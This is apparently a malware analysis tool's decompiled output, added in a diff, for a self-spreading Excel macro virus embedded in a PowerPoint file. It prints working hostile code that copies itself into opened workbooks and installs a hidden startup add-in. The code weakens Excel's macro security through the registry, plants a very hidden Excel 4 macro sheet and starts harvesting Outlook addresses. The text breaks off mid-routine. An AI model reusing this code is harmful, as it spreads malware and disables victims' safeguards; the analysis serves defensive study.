@@ -1,0 +1,883 @@
+PCODE:project                                    , Decode          , project=1 source=ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls
+PCODE:ThisWorkbook                              , Decode          , compiled_size=2559, body_size=278, lines=16, instructions=37
+PCODE:ThisWorkbook:0                            , Declaration     , xx As Application
+PCODE:ThisWorkbook:Workbook_open:1              , Decompiled      , Sub Workbook_open
+PCODE:ThisWorkbook:Workbook_open:2              , Decompiled      , xx = Application
+PCODE:ThisWorkbook:Workbook_open:3              , Decompiled      , On Error Resume Next
+PCODE:ThisWorkbook:Workbook_open:4              , Decompiled      , Application.DisplayAlerts = false
+PCODE:ThisWorkbook:Workbook_open:5              , Decompiled      , do_what()
+PCODE:ThisWorkbook:Workbook_open:6              , Decompiled      , End Sub
+PCODE:ThisWorkbook:xx_workbookOpen:7            , Decompiled      , Sub xx_workbookOpen
+PCODE:ThisWorkbook:xx_workbookOpen:8            , Decompiled      , On Error Resume Next
+PCODE:ThisWorkbook:xx_workbookOpen:9            , Decompiled      , wb.VBProject.References.AddFromGuid(GUID: "{0002E157-0000-0000-C000-000000000046}", Major: 5, Minor: 3)
+PCODE:ThisWorkbook:xx_workbookOpen:10           , Decompiled      , Application.ScreenUpdating = false
+PCODE:ThisWorkbook:xx_workbookOpen:11           , Decompiled      , Application.DisplayAlerts = false
+PCODE:ThisWorkbook:xx_workbookOpen:12           , Decompiled      , copystart(wb)
+PCODE:ThisWorkbook:xx_workbookOpen:13           , Decompiled      , Application.ScreenUpdating = true
+PCODE:ThisWorkbook:xx_workbookOpen:14           , Decompiled      , End Sub
+PCODE:ThisWorkbook:Workbook_open:2               , FullEvaluation    , xx[Excel.Application] -> Application
+PCODE:ThisWorkbook:Workbook_open:5               , PartialEvaluation , do_what()
+PCODE:ThisWorkbook:xx_workbookOpen:9             , HostAction        , wb[Excel.Workbook].VBProject.References.AddFromGuid(GUID: "{0002E157-0000-0000-C000-000000000046}", Major: 5, Minor: 3)
+PCODE:ThisWorkbook:xx_workbookOpen:12            , PartialEvaluation , copystart(wb)
+PCODE:Sheet1                                    , Decode          , compiled_size=978, body_size=14, lines=1, instructions=1
+PCODE:Sheet2                                    , Decode          , compiled_size=978, body_size=14, lines=1, instructions=1
+PCODE:Sheet3                                    , Decode          , compiled_size=978, body_size=14, lines=1, instructions=1
+PCODE:Sheet4                                    , Decode          , compiled_size=978, body_size=14, lines=1, instructions=1
+PCODE:Sheet5                                    , Decode          , compiled_size=978, body_size=14, lines=1, instructions=1
+PCODE:Sheet6                                    , Decode          , compiled_size=978, body_size=14, lines=1, instructions=1
+PCODE:Sheet7                                    , Decode          , compiled_size=978, body_size=14, lines=1, instructions=1
+PCODE:ToDOLE                                    , Decode          , compiled_size=39371, body_size=19694, lines=701, instructions=2864
+PCODE:ToDOLE:auto_open:0                        , Decompiled      , Sub auto_open
+PCODE:ToDOLE:auto_open:1                        , Decompiled      , Application.DisplayAlerts = false
+PCODE:ToDOLE:auto_open:2                        , Decompiled      , If (ThisWorkbook.Path <> Application.StartupPath) Then
+PCODE:ToDOLE:auto_open:3                        , Decompiled      , Application.ScreenUpdating = false
+PCODE:ToDOLE:auto_open:4                        , Decompiled      , delete_this_wk()
+PCODE:ToDOLE:auto_open:5                        , Decompiled      , copytoworkbook()
+PCODE:ToDOLE:auto_open:6                        , Decompiled      , If (Sheets(1).Name <> "Macro1") Then
+PCODE:ToDOLE:auto_open:6                        , Decompiled      , Movemacro4(ThisWorkbook)
+PCODE:ToDOLE:auto_open:6                        , Decompiled      , End If
+PCODE:ToDOLE:auto_open:7                        , Decompiled      , ThisWorkbook.Save
+PCODE:ToDOLE:auto_open:8                        , Decompiled      , Application.ScreenUpdating = true
+PCODE:ToDOLE:auto_open:9                        , Decompiled      , End If
+PCODE:ToDOLE:auto_open:10                       , Decompiled      , End Sub
+PCODE:ToDOLE:copytoworkbook:11                  , Decompiled      , Sub copytoworkbook
+PCODE:ToDOLE:copytoworkbook:12                  , Declaration     , DQUOTE = "\""
+PCODE:ToDOLE:copytoworkbook:13                  , Decompiled      , With ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule
+PCODE:ToDOLE:copytoworkbook:14                  , Decompiled      , InsertLines(1, "Public WithEvents xx As Application")
+PCODE:ToDOLE:copytoworkbook:15                  , Decompiled      , InsertLines(2, "Private Sub Workbook_open()")
+PCODE:ToDOLE:copytoworkbook:16                  , Decompiled      , InsertLines(3, "Set xx = Application")
+PCODE:ToDOLE:copytoworkbook:17                  , Decompiled      , InsertLines(4, "On Error Resume Next")
+PCODE:ToDOLE:copytoworkbook:18                  , Decompiled      , InsertLines(5, "Application.DisplayAlerts = False")
+PCODE:ToDOLE:copytoworkbook:19                  , Decompiled      , InsertLines(6, "Call do_what")
+PCODE:ToDOLE:copytoworkbook:20                  , Decompiled      , InsertLines(7, "End Sub")
+PCODE:ToDOLE:copytoworkbook:21                  , Decompiled      , InsertLines(8, "Private Sub xx_workbookOpen(ByVal wb As Workbook)")
+PCODE:ToDOLE:copytoworkbook:22                  , Decompiled      , InsertLines(9, "On Error Resume Next")
+PCODE:ToDOLE:copytoworkbook:23                  , Decompiled      , InsertLines(10, "wb.VBProject.References.AddFromGuid _")
+PCODE:ToDOLE:copytoworkbook:24                  , Decompiled      , InsertLines(11, (((("GUID:=" & DQUOTE) & "{0002E157-0000-0000-C000-000000000046}") & DQUOTE) & ", _"))
+PCODE:ToDOLE:copytoworkbook:25                  , Decompiled      , InsertLines(12, "Major:=5, Minor:=3")
+PCODE:ToDOLE:copytoworkbook:26                  , Decompiled      , InsertLines(13, "Application.ScreenUpdating = False")
+PCODE:ToDOLE:copytoworkbook:27                  , Decompiled      , InsertLines(14, "Application.DisplayAlerts = False")
+PCODE:ToDOLE:copytoworkbook:28                  , Decompiled      , InsertLines(15, "copystart wb")
+PCODE:ToDOLE:copytoworkbook:29                  , Decompiled      , InsertLines(16, "Application.ScreenUpdating = True")
+PCODE:ToDOLE:copytoworkbook:30                  , Decompiled      , InsertLines(17, "End Sub")
+PCODE:ToDOLE:copytoworkbook:32                  , Decompiled      , End With
+PCODE:ToDOLE:copytoworkbook:33                  , Decompiled      , End Sub
+PCODE:ToDOLE:delete_this_wk:35                  , Decompiled      , Sub delete_this_wk
+PCODE:ToDOLE:delete_this_wk:36                  , Declaration     , VBProj
+PCODE:ToDOLE:delete_this_wk:37                  , Declaration     , VBComp
+PCODE:ToDOLE:delete_this_wk:38                  , Declaration     , CodeMod
+PCODE:ToDOLE:delete_this_wk:40                  , Decompiled      , VBProj = ThisWorkbook.VBProject
+PCODE:ToDOLE:delete_this_wk:41                  , Decompiled      , VBComp = VBProj.VBComponents("ThisWorkbook")
+PCODE:ToDOLE:delete_this_wk:42                  , Decompiled      , CodeMod = VBComp.CodeModule
+PCODE:ToDOLE:delete_this_wk:43                  , Decompiled      , With CodeMod
+PCODE:ToDOLE:delete_this_wk:44                  , Decompiled      , DeleteLines(1, CountOfLines)
+PCODE:ToDOLE:delete_this_wk:45                  , Decompiled      , End With
+PCODE:ToDOLE:delete_this_wk:47                  , Decompiled      , End Sub
+PCODE:ToDOLE:do_what:48                         , Decompiled      , Function do_what
+PCODE:ToDOLE:do_what:49                         , Decompiled      , If (ThisWorkbook.Path <> Application.StartupPath) Then
+PCODE:ToDOLE:do_what:50                         , Decompiled      , RestoreAfterOpen()
+PCODE:ToDOLE:do_what:51                         , Decompiled      , OpenDoor()
+PCODE:ToDOLE:do_what:52                         , Decompiled      , Microsofthobby()
+PCODE:ToDOLE:do_what:53                         , Decompiled      , ActionJudge()
+PCODE:ToDOLE:do_what:54                         , Decompiled      , End If
+PCODE:ToDOLE:do_what:55                         , Decompiled      , End Function
+PCODE:ToDOLE:copystart:56                       , Decompiled      , Function copystart
+PCODE:ToDOLE:copystart:57                       , Decompiled      , On Error Resume Next
+PCODE:ToDOLE:copystart:59                       , Declaration     , VBProj1
+PCODE:ToDOLE:copystart:60                       , Declaration     , VBProj2
+PCODE:ToDOLE:copystart:61                       , Decompiled      , VBProj1 = Workbooks("k4.xls").VBProject
+PCODE:ToDOLE:copystart:62                       , Decompiled      , VBProj2 = wb.VBProject
+PCODE:ToDOLE:copystart:64                       , Decompiled      , If copymodule("ToDole", VBProj1, VBProj2, false) Then
+PCODE:ToDOLE:copystart:64                       , Decompiled      , Exit Function
+PCODE:ToDOLE:copystart:64                       , Decompiled      , End If
+PCODE:ToDOLE:copystart:65                       , Decompiled      , End Function
+PCODE:ToDOLE:copymodule:67                      , Decompiled      , Function copymodule
+PCODE:ToDOLE:copymodule:69                      , Decompiled      , On Error Resume Next
+PCODE:ToDOLE:copymodule:71                      , Declaration     , VBComp
+PCODE:ToDOLE:copymodule:72                      , Declaration     , FName As String
+PCODE:ToDOLE:copymodule:73                      , Declaration     , CompName As String
+PCODE:ToDOLE:copymodule:74                      , Declaration     , S As String
+PCODE:ToDOLE:copymodule:75                      , Declaration     , SlashPos As Long
+PCODE:ToDOLE:copymodule:76                      , Declaration     , ExtPos As Long
+PCODE:ToDOLE:copymodule:77                      , Declaration     , TempVBComp
+PCODE:ToDOLE:copymodule:79                      , Decompiled      , If (FromVBProject is nothing) Then
+PCODE:ToDOLE:copymodule:80                      , Decompiled      , copymodule = false
+PCODE:ToDOLE:copymodule:81                      , Decompiled      , Exit Function
+PCODE:ToDOLE:copymodule:82                      , Decompiled      , End If
+PCODE:ToDOLE:copymodule:84                      , Decompiled      , If (Trim(ModuleName) = vbNullString) Then
+PCODE:ToDOLE:copymodule:85                      , Decompiled      , copymodule = false
+PCODE:ToDOLE:copymodule:86                      , Decompiled      , Exit Function
+PCODE:ToDOLE:copymodule:87                      , Decompiled      , End If
+PCODE:ToDOLE:copymodule:89                      , Decompiled      , If (ToVBProject is nothing) Then
+PCODE:ToDOLE:copymodule:90                      , Decompiled      , copymodule = false
+PCODE:ToDOLE:copymodule:91                      , Decompiled      , Exit Function
+PCODE:ToDOLE:copymodule:92                      , Decompiled      , End If
+PCODE:ToDOLE:copymodule:94                      , Decompiled      , If (FromVBProject.Protection = vbext_pp_locked) Then
+PCODE:ToDOLE:copymodule:95                      , Decompiled      , copymodule = false
+PCODE:ToDOLE:copymodule:96                      , Decompiled      , Exit Function
+PCODE:ToDOLE:copymodule:97                      , Decompiled      , End If
+PCODE:ToDOLE:copymodule:99                      , Decompiled      , If (ToVBProject.Protection = vbext_pp_locked) Then
+PCODE:ToDOLE:copymodule:100                     , Decompiled      , copymodule = false
+PCODE:ToDOLE:copymodule:101                     , Decompiled      , Exit Function
+PCODE:ToDOLE:copymodule:102                     , Decompiled      , End If
+PCODE:ToDOLE:copymodule:104                     , Decompiled      , On Error Resume Next
+PCODE:ToDOLE:copymodule:105                     , Decompiled      , VBComp = FromVBProject.VBComponents(ModuleName)
+PCODE:ToDOLE:copymodule:106                     , Decompiled      , If (Err.Number <> 0) Then
+PCODE:ToDOLE:copymodule:107                     , Decompiled      , copymodule = false
+PCODE:ToDOLE:copymodule:108                     , Decompiled      , Exit Function
+PCODE:ToDOLE:copymodule:109                     , Decompiled      , End If
+PCODE:ToDOLE:copymodule:111                     , Decompiled      , FName = (((Environ("Temp") & "\\") & ModuleName) & ".bas")
+PCODE:ToDOLE:copymodule:112                     , Decompiled      , If (OverwriteExisting = true) Then
+PCODE:ToDOLE:copymodule:114                     , Decompiled      , If (Dir(FName, ((vbNormal + vbHidden) + vbSystem)) <> vbNullString) Then
+PCODE:ToDOLE:copymodule:115                     , Decompiled      , Err.Clear
+PCODE:ToDOLE:copymodule:116                     , Decompiled      , Kill(FName)
+PCODE:ToDOLE:copymodule:117                     , Decompiled      , If (Err.Number <> 0) Then
+PCODE:ToDOLE:copymodule:118                     , Decompiled      , copymodule = false
+PCODE:ToDOLE:copymodule:119                     , Decompiled      , Exit Function
+PCODE:ToDOLE:copymodule:120                     , Decompiled      , End If
+PCODE:ToDOLE:copymodule:121                     , Decompiled      , End If
+PCODE:ToDOLE:copymodule:122                     , Decompiled      , With ToVBProject.VBComponents
+PCODE:ToDOLE:copymodule:123                     , Decompiled      , Remove(Item(ModuleName))
+PCODE:ToDOLE:copymodule:124                     , Decompiled      , End With
+PCODE:ToDOLE:copymodule:125                     , Decompiled      , Else
+PCODE:ToDOLE:copymodule:127                     , Decompiled      , Err.Clear
+PCODE:ToDOLE:copymodule:128                     , Decompiled      , VBComp = ToVBProject.VBComponents(ModuleName)
+PCODE:ToDOLE:copymodule:129                     , Decompiled      , If (Err.Number <> 0) Then
+PCODE:ToDOLE:copymodule:130                     , Decompiled      , If (Err.Number = 9) Then
+PCODE:ToDOLE:copymodule:132                     , Decompiled      , Else
+PCODE:ToDOLE:copymodule:134                     , Decompiled      , copymodule = false
+PCODE:ToDOLE:copymodule:135                     , Decompiled      , Exit Function
+PCODE:ToDOLE:copymodule:136                     , Decompiled      , End If
+PCODE:ToDOLE:copymodule:137                     , Decompiled      , End If
+PCODE:ToDOLE:copymodule:138                     , Decompiled      , End If
+PCODE:ToDOLE:copymodule:140                     , Decompiled      , FromVBProject.VBComponents(ModuleName, FileName: FName).Export(<omitted>)
+PCODE:ToDOLE:copymodule:142                     , Decompiled      , SlashPos = InStrRev(FName, "\\")
+PCODE:ToDOLE:copymodule:143                     , Decompiled      , ExtPos = InStrRev(FName, ".")
+PCODE:ToDOLE:copymodule:144                     , Decompiled      , CompName = Mid(FName, (SlashPos + 1), ((ExtPos - SlashPos) - 1))
+PCODE:ToDOLE:copymodule:146                     , Decompiled      , VBComp = nothing
+PCODE:ToDOLE:copymodule:147                     , Decompiled      , VBComp = ToVBProject.VBComponents(CompName)
+PCODE:ToDOLE:copymodule:149                     , Decompiled      , If (VBComp is nothing) Then
+PCODE:ToDOLE:copymodule:150                     , Decompiled      , ToVBProject.VBComponents.Import(FileName: FName)
+PCODE:ToDOLE:copymodule:151                     , Decompiled      , Else
+PCODE:ToDOLE:copymodule:152                     , Decompiled      , If (VBComp.Type = vbext_ct_Document) Then
+PCODE:ToDOLE:copymodule:154                     , Decompiled      , TempVBComp = ToVBProject.VBComponents.Import(FName)
+PCODE:ToDOLE:copymodule:156                     , Decompiled      , With VBComp.CodeModule
+PCODE:ToDOLE:copymodule:157                     , Decompiled      , DeleteLines(1, CountOfLines)
+PCODE:ToDOLE:copymodule:158                     , Decompiled      , S = TempVBComp.CodeModule.Lines(1, TempVBComp.CodeModule.CountOfLines)
+PCODE:ToDOLE:copymodule:159                     , Decompiled      , InsertLines(1, S)
+PCODE:ToDOLE:copymodule:160                     , Decompiled      , End With
+PCODE:ToDOLE:copymodule:161                     , Decompiled      , On Error GoTo 0
+PCODE:ToDOLE:copymodule:162                     , Decompiled      , ToVBProject.VBComponents.Remove(TempVBComp)
+PCODE:ToDOLE:copymodule:163                     , Decompiled      , End If
+PCODE:ToDOLE:copymodule:164                     , Decompiled      , End If
+PCODE:ToDOLE:copymodule:165                     , Decompiled      , Kill(FName)
+PCODE:ToDOLE:copymodule:166                     , Decompiled      , copymodule = true
+PCODE:ToDOLE:copymodule:167                     , Decompiled      , End Function
+PCODE:ToDOLE:Microsofthobby:169                 , Decompiled      , Function Microsofthobby
+PCODE:ToDOLE:Microsofthobby:170                 , Declaration     , myfile0 As String
+PCODE:ToDOLE:Microsofthobby:171                 , Declaration     , MyFile As String
+PCODE:ToDOLE:Microsofthobby:172                 , Decompiled      , On Error Resume Next
+PCODE:ToDOLE:Microsofthobby:173                 , Decompiled      , myfile0 = ThisWorkbook.FullName
+PCODE:ToDOLE:Microsofthobby:174                 , Decompiled      , MyFile = (Application.StartupPath & "\\k4.xls")
+PCODE:ToDOLE:Microsofthobby:175                 , Decompiled      , If (WorkbookOpen("k4.xls") and (ThisWorkbook.Path <> Application.StartupPath)) Then
+PCODE:ToDOLE:Microsofthobby:175                 , Decompiled      , Workbooks("k4.xls").Close(false)
+PCODE:ToDOLE:Microsofthobby:175                 , Decompiled      , End If
+PCODE:ToDOLE:Microsofthobby:176                 , Decompiled      , Shell((((Environ("comspec") & " /c attrib -S -h \"") & Application.StartupPath) & "\\K4.XLS\""), vbMinimizedFocus)
+PCODE:ToDOLE:Microsofthobby:177                 , Decompiled      , Shell((((Environ("comspec") & " /c Del /F /Q \"") & Application.StartupPath) & "\\K4.XLS\""), vbMinimizedFocus)
+PCODE:ToDOLE:Microsofthobby:178                 , Decompiled      , Shell((((Environ("comspec") & " /c RD /S /Q \"") & Application.StartupPath) & "\\K4.XLS\""), vbMinimizedFocus)
+PCODE:ToDOLE:Microsofthobby:180                 , Decompiled      , If (ThisWorkbook.Path <> Application.StartupPath) Then
+PCODE:ToDOLE:Microsofthobby:181                 , Decompiled      , Application.ScreenUpdating = false
+PCODE:ToDOLE:Microsofthobby:182                 , Decompiled      , ThisWorkbook.IsAddin = true
+PCODE:ToDOLE:Microsofthobby:183                 , Decompiled      , ThisWorkbook.SaveCopyAs(MyFile)
+PCODE:ToDOLE:Microsofthobby:184                 , Decompiled      , ThisWorkbook.IsAddin = false
+PCODE:ToDOLE:Microsofthobby:185                 , Decompiled      , Application.ScreenUpdating = true
+PCODE:ToDOLE:Microsofthobby:186                 , Decompiled      , End If
+PCODE:ToDOLE:Microsofthobby:187                 , Decompiled      , End Function
+PCODE:ToDOLE:OpenDoor:189                       , Decompiled      , Function OpenDoor
+PCODE:ToDOLE:OpenDoor:190                       , Declaration     , Fso
+PCODE:ToDOLE:OpenDoor:190                       , Declaration     , RK1 As String
+PCODE:ToDOLE:OpenDoor:190                       , Declaration     , RK2 As String
+PCODE:ToDOLE:OpenDoor:190                       , Declaration     , RK3 As String
+PCODE:ToDOLE:OpenDoor:190                       , Declaration     , RK4 As String
+PCODE:ToDOLE:OpenDoor:191                       , Declaration     , KValue1 As Variant
+PCODE:ToDOLE:OpenDoor:191                       , Declaration     , KValue2 As Variant
+PCODE:ToDOLE:OpenDoor:192                       , Declaration     , VS As String
+PCODE:ToDOLE:OpenDoor:193                       , Decompiled      , On Error Resume Next
+PCODE:ToDOLE:OpenDoor:194                       , Decompiled      , VS = Application.Version
+PCODE:ToDOLE:OpenDoor:195                       , Decompiled      , Fso = CreateObject("scRiPTinG.fiLEsysTeMoBjEcT")
+PCODE:ToDOLE:OpenDoor:197                       , Decompiled      , RK1 = (("HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\" & VS) & "\\Excel\\Security\\AccessVBOM")
+PCODE:ToDOLE:OpenDoor:198                       , Decompiled      , RK2 = (("HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\" & VS) & "\\Excel\\Security\\Level")
+PCODE:ToDOLE:OpenDoor:199                       , Decompiled      , RK3 = (("HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Office\\" & VS) & "\\Excel\\Security\\AccessVBOM")
+PCODE:ToDOLE:OpenDoor:200                       , Decompiled      , RK4 = (("HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Office\\" & VS) & "\\Excel\\Security\\Level")
+PCODE:ToDOLE:OpenDoor:202                       , Decompiled      , KValue1 = 1
+PCODE:ToDOLE:OpenDoor:203                       , Decompiled      , KValue2 = 1
+PCODE:ToDOLE:OpenDoor:205                       , Decompiled      , WReg(RK1, KValue1, "REG_DWORD")
+PCODE:ToDOLE:OpenDoor:206                       , Decompiled      , WReg(RK2, KValue2, "REG_DWORD")
+PCODE:ToDOLE:OpenDoor:207                       , Decompiled      , WReg(RK3, KValue1, "REG_DWORD")
+PCODE:ToDOLE:OpenDoor:208                       , Decompiled      , WReg(RK4, KValue2, "REG_DWORD")
+PCODE:ToDOLE:OpenDoor:210                       , Decompiled      , End Function
+PCODE:ToDOLE:WReg:212                           , Decompiled      , Sub WReg
+PCODE:ToDOLE:WReg:213                           , Declaration     , oWshell
+PCODE:ToDOLE:WReg:214                           , Decompiled      , oWshell = CreateObject("WScript.Shell")
+PCODE:ToDOLE:WReg:215                           , Decompiled      , If (ValueType = "") Then
+PCODE:ToDOLE:WReg:216                           , Decompiled      , oWshell.RegWrite(strkey, Value)
+PCODE:ToDOLE:WReg:217                           , Decompiled      , Else
+PCODE:ToDOLE:WReg:218                           , Decompiled      , oWshell.RegWrite(strkey, Value, ValueType)
+PCODE:ToDOLE:WReg:219                           , Decompiled      , End If
+PCODE:ToDOLE:WReg:220                           , Decompiled      , oWshell = nothing
+PCODE:ToDOLE:WReg:221                           , Decompiled      , End Sub
+PCODE:ToDOLE:Movemacro4:224                     , Decompiled      , Sub Movemacro4
+PCODE:ToDOLE:Movemacro4:225                     , Decompiled      , On Error Resume Next
+PCODE:ToDOLE:Movemacro4:227                     , Declaration     , sht As Object
+PCODE:ToDOLE:Movemacro4:229                     , Decompiled      , wb.Sheets(1).Select
+PCODE:ToDOLE:Movemacro4:230                     , Decompiled      , Sheets.Add(Type: xlExcel4MacroSheet)
+PCODE:ToDOLE:Movemacro4:231                     , Decompiled      , ActiveSheet.Name = "Macro1"
+PCODE:ToDOLE:Movemacro4:233                     , Decompiled      , Range("A2").Select
+PCODE:ToDOLE:Movemacro4:234                     , Decompiled      , ActiveCell.FormulaR1C1 = "=ERROR(FALSE)"
+PCODE:ToDOLE:Movemacro4:235                     , Decompiled      , Range("A3").Select
+PCODE:ToDOLE:Movemacro4:236                     , Decompiled      , ActiveCell.FormulaR1C1 = (("=IF(ERROR.TYPE(RUN(\"" & Application.UserName) & "\"))=4)")
+PCODE:ToDOLE:Movemacro4:237                     , Decompiled      , Range("A4").Select
+PCODE:ToDOLE:Movemacro4:238                     , Decompiled      , ActiveCell.FormulaR1C1 = (((("=ALERT(\"\u{bd}\u{fb}\u{d3}\u{c3}\u{ba}\u{ea}\u{a3}\u{ac}\u{b9}\u{d8}\u{b1}\u{d5} " & Chr(10)) & Now) & Chr(10)) & "Please Enable Macro!\",3)")
+PCODE:ToDOLE:Movemacro4:239                     , Decompiled      , Range("A5").Select
+PCODE:ToDOLE:Movemacro4:240                     , Decompiled      , ActiveCell.FormulaR1C1 = "=FILE.CLOSE(FALSE)"
+PCODE:ToDOLE:Movemacro4:241                     , Decompiled      , Range("A6").Select
+PCODE:ToDOLE:Movemacro4:242                     , Decompiled      , ActiveCell.FormulaR1C1 = "=END.IF()"
+PCODE:ToDOLE:Movemacro4:243                     , Decompiled      , Range("A7").Select
+PCODE:ToDOLE:Movemacro4:244                     , Decompiled      , ActiveCell.FormulaR1C1 = "=RETURN()"
+PCODE:ToDOLE:Movemacro4:246                     , Decompiled      , For Each sht In wb.Sheets
+PCODE:ToDOLE:Movemacro4:247                     , Decompiled      , wb.Names.Add((sht.Name & "!Auto_Activate"), "=Macro1!$A$2", false)
+PCODE:ToDOLE:Movemacro4:248                     , Decompiled      , Next
+PCODE:ToDOLE:Movemacro4:249                     , Decompiled      , wb.Excel4MacroSheets(1).Visible = xlSheetVeryHidden
+PCODE:ToDOLE:Movemacro4:250                     , Decompiled      , End Sub
+PCODE:ToDOLE:WorkbookOpen:252                   , Decompiled      , Function WorkbookOpen
+PCODE:ToDOLE:WorkbookOpen:253                   , Decompiled      , WorkbookOpen = false
+PCODE:ToDOLE:WorkbookOpen:254                   , Decompiled      , On Error GoTo WorkBookNotOpen
+PCODE:ToDOLE:WorkbookOpen:255                   , Decompiled      , If ((len Application.Workbooks(WorkBookName).Name) > 0) Then
+PCODE:ToDOLE:WorkbookOpen:256                   , Decompiled      , WorkbookOpen = true
+PCODE:ToDOLE:WorkbookOpen:257                   , Decompiled      , Exit Function
+PCODE:ToDOLE:WorkbookOpen:258                   , Decompiled      , End If
+PCODE:ToDOLE:WorkbookOpen:259                   , Decompiled      , WorkBookNotOpen:
+PCODE:ToDOLE:WorkbookOpen:260                   , Decompiled      , End Function
+PCODE:ToDOLE:ActionJudge:262                    , Decompiled      , Sub ActionJudge
+PCODE:ToDOLE:ActionJudge:263                    , Declaration     , T1 As Date = "10:00:00"
+PCODE:ToDOLE:ActionJudge:264                    , Declaration     , T2 As Date = "11:00:00"
+PCODE:ToDOLE:ActionJudge:265                    , Declaration     , T3 As Date = "14:00:00"
+PCODE:ToDOLE:ActionJudge:266                    , Declaration     , T4 As Date = "15:00:00"
+PCODE:ToDOLE:ActionJudge:267                    , Declaration     , SentTime As Date
+PCODE:ToDOLE:ActionJudge:267                    , Declaration     , WshShell
+PCODE:ToDOLE:ActionJudge:269                    , Decompiled      , WshShell = CreateObject("WScript.Shell")
+PCODE:ToDOLE:ActionJudge:270                    , Decompiled      , If (not (InStr(UCase(WshShell.RegRead("HKEY_CLASSES_ROOT\\mailto\\shell\\open\\command\\")), "OUTLOOK.EXE") > 0)) Then
+PCODE:ToDOLE:ActionJudge:270                    , Decompiled      , Exit Sub
+PCODE:ToDOLE:ActionJudge:270                    , Decompiled      , End If
+PCODE:ToDOLE:ActionJudge:272                    , Decompiled      , If (((Time >= T1) and (Time <= T2)) or ((Time >= T3) and (Time <= T4))) Then
+PCODE:ToDOLE:ActionJudge:273                    , Decompiled      , If (ReadOut("D:\\Collected_Address:frag1.txt") = "1") Then
+PCODE:ToDOLE:ActionJudge:274                    , Decompiled      , Exit Sub
+PCODE:ToDOLE:ActionJudge:275                    , Decompiled      , Else
+PCODE:ToDOLE:ActionJudge:276                    , Decompiled      , CreateFile("1", "D:\\Collected_Address:frag1.txt")
+PCODE:ToDOLE:ActionJudge:277                    , Decompiled      , search_in_OL()
+PCODE:ToDOLE:ActionJudge:278                    , Decompiled      , End If
+PCODE:ToDOLE:ActionJudge:279                    , Decompiled      , Else
+PCODE:ToDOLE:ActionJudge:280                    , Decompiled      , If (not if_outlook_open) Then
+PCODE:ToDOLE:ActionJudge:280                    , Decompiled      , Exit Sub
+PCODE:ToDOLE:ActionJudge:280                    , Decompiled      , End If
+PCODE:ToDOLE:ActionJudge:281                    , Decompiled      , If (((Time > T2) and (Time <= DateAdd("n", 10, T2))) or ((Time > T4) and (Time <= DateAdd("n", 10, T4)))) Then
+PCODE:ToDOLE:ActionJudge:282                    , Decompiled      , Exit Sub
+PCODE:ToDOLE:ActionJudge:283                    , Decompiled      , Else
+PCODE:ToDOLE:ActionJudge:284                    , Decompiled      , SentTime = DateAdd("n", (-21), Now)
+PCODE:ToDOLE:ActionJudge:285                    , Decompiled      , On Error GoTo timeError
+PCODE:ToDOLE:ActionJudge:286                    , Decompiled      , SentTime = CDate(ReadOut("D:\\Collected_Address:frag2.txt"))
+PCODE:ToDOLE:ActionJudge:287                    , Decompiled      , timeError:
+PCODE:ToDOLE:ActionJudge:288                    , Decompiled      , If ((Now < DateAdd("n", 20, SentTime)) or (ReadOut("D:\\Collected_Address\\log.txt") = "")) Then
+PCODE:ToDOLE:ActionJudge:289                    , Decompiled      , Exit Sub
+PCODE:ToDOLE:ActionJudge:290                    , Decompiled      , Else
+PCODE:ToDOLE:ActionJudge:291                    , Decompiled      , CreateFile("", "D:\\Collected_Address:frag1.txt")
+PCODE:ToDOLE:ActionJudge:292                    , Decompiled      , CreateFile(Now, "D:\\Collected_Address:frag2.txt")
+PCODE:ToDOLE:ActionJudge:293                    , Decompiled      , CreatCab_SendMail()
+PCODE:ToDOLE:ActionJudge:294                    , Decompiled      , End If
+PCODE:ToDOLE:ActionJudge:295                    , Decompiled      , End If
+PCODE:ToDOLE:ActionJudge:296                    , Decompiled      , End If
+PCODE:ToDOLE:ActionJudge:297                    , Decompiled      , End Sub
+PCODE:ToDOLE:search_in_OL:300                   , Decompiled      , Sub search_in_OL
+PCODE:ToDOLE:search_in_OL:301                   , Declaration     , i As Integer
+PCODE:ToDOLE:search_in_OL:301                   , Declaration     , AttName As String
+PCODE:ToDOLE:search_in_OL:301                   , Declaration     , AddVbsFile As String
+PCODE:ToDOLE:search_in_OL:301                   , Declaration     , AddListFile As String
+PCODE:ToDOLE:search_in_OL:301                   , Declaration     , fs As Object
+PCODE:ToDOLE:search_in_OL:301                   , Declaration     , WshShell As Object
+PCODE:ToDOLE:search_in_OL:303                   , Decompiled      , On Error Resume Next
+PCODE:ToDOLE:search_in_OL:304                   , Decompiled      , fs = CreateObject("scripting.filesystemobject")
+PCODE:ToDOLE:search_in_OL:305                   , Decompiled      , WshShell = CreateObject("WScript.Shell")
+PCODE:ToDOLE:search_in_OL:307                   , Decompiled      , If (fs.Folderexists("E:\\KK") = false) Then
+PCODE:ToDOLE:search_in_OL:307                   , Decompiled      , fs.CreateFolder("E:\\KK")
+PCODE:ToDOLE:search_in_OL:307                   , Decompiled      , End If
+PCODE:ToDOLE:search_in_OL:308                   , Decompiled      , AttName = Replace(Replace(Left(ThisWorkbook.Name, ((len ThisWorkbook.Name) - 4)), " ", "_"), ".", "_")
+PCODE:ToDOLE:search_in_OL:309                   , Decompiled      , AddVbsFile_clear = (("E:\\KK\\" & AttName) & "_clear.vbs")
+PCODE:ToDOLE:search_in_OL:310                   , Decompiled      , i = FreeFile
+PCODE:ToDOLE:search_in_OL:311                   , Decompiled      , Open AddVbsFile_clear For Output Access Write As #i
+PCODE:ToDOLE:search_in_OL:313                   , Decompiled      , Print #i, "On error Resume Next"
+PCODE:ToDOLE:search_in_OL:314                   , Decompiled      , Print #i, "Dim wsh, tle, T0, i"
+PCODE:ToDOLE:search_in_OL:315                   , Decompiled      , Print #i, "  T0 = Timer"
+PCODE:ToDOLE:search_in_OL:316                   , Decompiled      , Print #i, (("  Set wsh=createobject(\"" & "wscript.shell\"") & ")")
+PCODE:ToDOLE:search_in_OL:317                   , Decompiled      , Print #i, (("  tle = \"" & "Microsoft Office Outlook\"") & "")
+PCODE:ToDOLE:search_in_OL:318                   , Decompiled      , Print #i, "For i = 1 To 1000"
+PCODE:ToDOLE:search_in_OL:319                   , Decompiled      , Print #i, "    If Timer - T0 > 60 Then Exit For"
+PCODE:ToDOLE:search_in_OL:320                   , Decompiled      , Print #i, "  Call Refresh()"
